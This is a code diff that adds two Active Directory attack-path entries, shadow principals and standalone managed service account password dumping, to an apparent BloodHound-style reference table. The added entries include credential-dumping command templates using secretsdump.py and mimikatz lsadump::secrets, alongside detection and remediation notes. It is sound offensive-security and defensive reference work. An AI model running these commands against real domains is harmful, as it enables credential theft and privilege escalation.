@@ -196,6 +196,19 @@ export const EDGE_INTEL = {
     references: ["BloodHound CE Edge: CoerceToTGT"]
   },
 
+  HasShadowPrincipal: {
+    category: "Identity",
+    mitre: "T1098 (Account Manipulation)",
+    summary: "The source is a member of a PAM shadow principal that carries the target's SID, so its Kerberos tickets hold the target's rights without group membership.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# Authenticate as ${srcSam}; the PAC carries the shadow SID\n` +
+      `getTGT.py '${dom}/${srcSam}:<pass>' -dc-ip ${dc}`,
+    windowsAbuse: () => `Get-ADObject -SearchBase "CN=Shadow Principal Configuration,CN=Services,$((Get-ADRootDSE).configurationNamingContext)" -Filter * -Properties member,msDS-ShadowPrincipalSid`,
+    opsec: "Ordinary logons by the source. The membership does not show in reviews of the privileged group.",
+    remediation: "Remove members that are not approved, and use time-limited membership for the rest.",
+    references: ["Microsoft [MS-ADTS] 3.1.1.9.2: Privileged Access Management Optional Feature"]
+  },
+
   HasSIDHistory: {
     category: "Identity",
     mitre: "T1134.005 (Access Token Manipulation: SID-History Injection)",
@@ -399,6 +412,20 @@ export const EDGE_INTEL = {
     opsec: "Triggers Event ID 5136 (servicePrincipalName modified) + Event ID 4769 (TGS service ticket request).",
     remediation: "Remove WriteProperty(servicePrincipalName) ACE and enforce AES-only Kerberos + 25+ char service passwords.",
     references: ["BloodHound CE Edge: WriteSPN", "MITRE ATT&CK T1558.003"]
+  },
+
+  DumpSMSAPassword: {
+    category: "Credential Access",
+    mitre: "T1003.004 (OS Credential Dumping: LSA Secrets)",
+    summary: "A standalone managed service account is installed on this computer, which keeps the account's password in its LSA secrets. A local administrator on the computer can read it.",
+    linuxAbuse: ({ srcSam, dom }) =>
+      `# As a local administrator on ${srcSam}\n` +
+      `secretsdump.py '${dom}/<admin>:<pass>@${srcSam}'\n` +
+      `# LSA secret: _SC_{262E99C9-6160-4871-ACEC-4E61736B6F21}_<sMSA>`,
+    windowsAbuse: () => `# As SYSTEM on the host\nmimikatz # privilege::debug\nmimikatz # token::elevate\nmimikatz # lsadump::secrets`,
+    opsec: "Reads the SECURITY and SYSTEM registry hives (Event ID 4656 when auditing is on); EDR commonly alerts on it.",
+    remediation: "Replace the standalone MSA with a gMSA, and remove rights it does not need outside this host.",
+    references: ["BloodHound CE Edge: DumpSMSAPassword"]
   },
 
   ReadGMSAPassword: {
